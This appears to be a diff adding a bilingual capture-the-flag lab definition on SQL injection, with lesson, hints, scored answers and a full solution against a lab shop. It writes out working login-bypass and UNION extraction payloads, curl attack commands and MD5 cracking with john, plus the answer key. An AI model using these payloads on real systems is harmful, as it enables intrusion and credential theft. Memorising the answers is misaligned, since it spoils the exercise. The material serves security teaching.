@@ -1,0 +1,185 @@
+id: w01-sqli
+path: web
+area: web
+level: facile
+score: 4
+order: 1
+tags: [sqli, login-bypass, union, sqlite, md5]
+guides: [sql-injection, web-recon, password]
+cwes: [89, 209, 916]
+title: {it: "W01 · SQL injection", en: "W01 · SQL injection"}
+summary:
+  it: "Un negozio online che costruisce le query incollando quello che scrivi: login aggirato e dati estratti con UNION."
+  en: "An online shop that builds queries by pasting what you type: login bypassed and data extracted with UNION."
+lesson:
+  it: |
+    ## L'idea
+    Se un'applicazione scrive `... WHERE utente='` + *input* + `'`, un apice nell'input **chiude la stringa**
+    e tutto quello che segue diventa SQL. È la vulnerabilità web più famosa (CWE-89).
+
+    ## I tre passi
+    1. **Rileva**: un `'` nel campo provoca un errore del database o cambia la pagina.
+    2. **Aggira** un controllo: `admin'-- -` (il `--` commenta il resto della query) oppure `' OR 1=1-- -`.
+    3. **Estrai** con `UNION SELECT`: stesso numero di colonne della query originale, poi chiedi al
+       database le sue tabelle. In SQLite l'elenco è in `sqlite_master`:
+       ```
+       zzz' UNION SELECT name, sql, 1 FROM sqlite_master-- -
+       ```
+
+    ## Da terminale
+    ```
+    curl -G --data-urlencode "q=zzz' UNION SELECT 1,2,3-- -" http://10.66.21.10/
+    curl -i -d "utente=admin'-- -&password=x" http://10.66.21.10/login
+    ```
+    La guida *SQL injection dalle basi* spiega ogni passo con calma.
+  en: |
+    ## The idea
+    If an application writes `... WHERE user='` + *input* + `'`, a quote in the input **closes the string**
+    and whatever follows becomes SQL. It is the most famous web vulnerability (CWE-89).
+
+    ## The three steps
+    1. **Detect**: a `'` in the field causes a database error or changes the page.
+    2. **Bypass** a check: `admin'-- -` (the `--` comments out the rest of the query) or `' OR 1=1-- -`.
+    3. **Extract** with `UNION SELECT`: same number of columns as the original query, then ask the
+       database for its tables. In SQLite the list lives in `sqlite_master`:
+       ```
+       zzz' UNION SELECT name, sql, 1 FROM sqlite_master-- -
+       ```
+
+    ## From the terminal
+    ```
+    curl -G --data-urlencode "q=zzz' UNION SELECT 1,2,3-- -" http://10.66.21.10/
+    curl -i -d "utente=admin'-- -&password=x" http://10.66.21.10/login
+    ```
+    The *SQL injection from the ground up* guide walks through every step.
+briefing:
+  it: |
+    La *Ferramenta Bianchi* ha appena messo online il suo catalogo su **http://10.66.21.10/**, scritto da
+    un nipote del titolare "in un weekend". Verifica se è sicuro.
+
+    Obiettivi:
+    1. entra nell'**area riservata come amministratore** senza conoscere la password;
+    2. leggi il contenuto della tabella che il negozio usa per i **segreti**;
+    3. scopri la password in chiaro dell'utente **magazzino**.
+  en: |
+    *Ferramenta Bianchi*, a hardware shop, just put its catalogue online at **http://10.66.21.10/**, written
+    by the owner's nephew "over a weekend". Check whether it is secure.
+
+    Goals:
+    1. get into the **restricted area as administrator** without knowing the password;
+    2. read the table the shop uses for its **secrets**;
+    3. find the clear-text password of the **magazzino** (warehouse) user.
+networks:
+  - {name: lan, subnet: 10.66.21.0/24, attacker: true}
+hosts:
+  - {name: shop, build: app, hostname: negozio, ips: {lan: 10.66.21.10}, mem_mb: 48, cpus: 0.5}
+flags:
+  - {id: login, title: {it: "Login come admin", en: "Login as admin"}, points: 25, host: shop, path: /app/data/login.txt, mode: "0644"}
+  - {id: union, title: {it: "Tabella dei segreti", en: "Secrets table"}, points: 35, host: shop, path: /app/data/union.txt, mode: "0644"}
+questions:
+  - {id: columns, points: 5, prompt: {it: "Quante colonne restituisce la query della ricerca?", en: "How many columns does the search query return?"}, answers: ["3", "tre", "three"]}
+  - {id: dbms, points: 5, prompt: {it: "Quale database usa il negozio?", en: "Which database does the shop use?"}, answers: ["sqlite", "sqlite3", "re:sqlite ?3?"]}
+  - {id: magazzino, points: 10, prompt: {it: "Password in chiaro dell'utente magazzino?", en: "Clear-text password of the magazzino user?"}, answers: ["amoremio"]}
+hints:
+  - {cost: 3, text: {it: "Scrivi un apice `'` nella ricerca e poi nel campo utente del login: leggi bene l'errore.", en: "Type a quote `'` in the search box and then in the login user field: read the error carefully."}}
+  - {cost: 5, text: {it: "Login: utente `admin'-- -`, password qualsiasi. Ricerca: `zzz' UNION SELECT name, sql, 1 FROM sqlite_master-- -`.", en: "Login: user `admin'-- -`, any password. Search: `zzz' UNION SELECT name, sql, 1 FROM sqlite_master-- -`."}}
+  - {cost: 10, text: {it: "`zzz' UNION SELECT nome, valore, 1 FROM segreti-- -` e `zzz' UNION SELECT utente, password_md5, ruolo FROM utenti-- -`; l'hash di magazzino è MD5: john con rockyou.", en: "`zzz' UNION SELECT nome, valore, 1 FROM segreti-- -` and `zzz' UNION SELECT utente, password_md5, ruolo FROM utenti-- -`; magazzino's hash is MD5: john with rockyou."}}
+solution:
+  it: |
+    ## 1. Rilevare l'iniezione
+    Nel campo di ricerca scrivi `'`:
+    ```
+    curl -s -G --data-urlencode "q='" http://10.66.21.10/ | grep -i errore
+    ```
+    *Errore del database: unrecognized token* — il testo finisce dentro la query senza protezione, e il
+    messaggio rivela anche il motore: **SQLite**.
+
+    ## 2. Login come amministratore
+    Il login fa più o meno `SELECT ... FROM utenti WHERE utente='INPUT' AND password_md5='HASH'`.
+    Con `admin'-- -` la condizione sulla password viene commentata:
+    ```
+    curl -s -i -d "utente=admin'-- -&password=x" http://10.66.21.10/login | grep -i set-cookie
+    curl -s -b "sid=VALORE_DEL_COOKIE" http://10.66.21.10/area
+    ```
+    Dal browser è lo stesso: utente `admin'-- -`, password qualsiasi. L'area mostra la prima flag.
+
+    ## 3. Quante colonne?
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT 1,2-- -" http://10.66.21.10/ | grep -i errore
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT 1,2,3-- -" http://10.66.21.10/ | grep "<td>"
+    ```
+    Con 2 colonne: errore (*SELECTs to the left and right of UNION do not have the same number of result
+    columns*). Con **3** funziona e la tabella mostra `1 | 2 | 3`. `zzz` serve a non avere prodotti veri
+    nel risultato.
+
+    ## 4. Le tabelle
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT name, sql, 1 FROM sqlite_master-- -" http://10.66.21.10/
+    ```
+    Ci sono `prodotti`, `utenti(utente, password_md5, ruolo)` e **`segreti(nome, valore)`**.
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT nome, valore, 1 FROM segreti-- -" http://10.66.21.10/
+    ```
+    La riga `flag` contiene la seconda flag (c'è anche una chiave API dei fornitori: in un caso reale
+    sarebbe il danno peggiore).
+
+    ## 5. La password di magazzino
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT utente, password_md5, ruolo FROM utenti-- -" http://10.66.21.10/
+    echo 'magazzino:0227a00441f0bbe2002671d2c592c360' > h.txt
+    john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt h.txt
+    ```
+    Risultato: **amoremio**.
+
+    ## Correzione
+    Query parametrizzate (`db.execute("... WHERE utente=?", (utente,))`), password con hash lenti e salt,
+    errori del database mai mostrati all'utente.
+  en: |
+    ## 1. Detecting the injection
+    Type `'` in the search box:
+    ```
+    curl -s -G --data-urlencode "q='" http://10.66.21.10/ | grep -i errore
+    ```
+    *Errore del database: unrecognized token* — the text ends up inside the query unprotected, and the
+    message also reveals the engine: **SQLite**.
+
+    ## 2. Login as administrator
+    The login runs roughly `SELECT ... FROM utenti WHERE utente='INPUT' AND password_md5='HASH'`.
+    With `admin'-- -` the password condition is commented out:
+    ```
+    curl -s -i -d "utente=admin'-- -&password=x" http://10.66.21.10/login | grep -i set-cookie
+    curl -s -b "sid=COOKIE_VALUE" http://10.66.21.10/area
+    ```
+    In the browser it is the same: user `admin'-- -`, any password. The area shows the first flag.
+
+    ## 3. How many columns?
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT 1,2-- -" http://10.66.21.10/ | grep -i errore
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT 1,2,3-- -" http://10.66.21.10/ | grep "<td>"
+    ```
+    With 2 columns: error (*SELECTs to the left and right of UNION do not have the same number of result
+    columns*). With **3** it works and the table shows `1 | 2 | 3`. `zzz` keeps real products out of the
+    result.
+
+    ## 4. The tables
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT name, sql, 1 FROM sqlite_master-- -" http://10.66.21.10/
+    ```
+    There are `prodotti`, `utenti(utente, password_md5, ruolo)` and **`segreti(nome, valore)`**.
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT nome, valore, 1 FROM segreti-- -" http://10.66.21.10/
+    ```
+    The `flag` row holds the second flag (there is a supplier API key too: in a real case that would be the
+    worst damage).
+
+    ## 5. magazzino's password
+    ```
+    curl -s -G --data-urlencode "q=zzz' UNION SELECT utente, password_md5, ruolo FROM utenti-- -" http://10.66.21.10/
+    echo 'magazzino:0227a00441f0bbe2002671d2c592c360' > h.txt
+    john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt h.txt
+    ```
+    Result: **amoremio**.
+
+    ## Fix
+    Parameterised queries (`db.execute("... WHERE utente=?", (user,))`), slow salted password hashes, database
+    errors never shown to users.
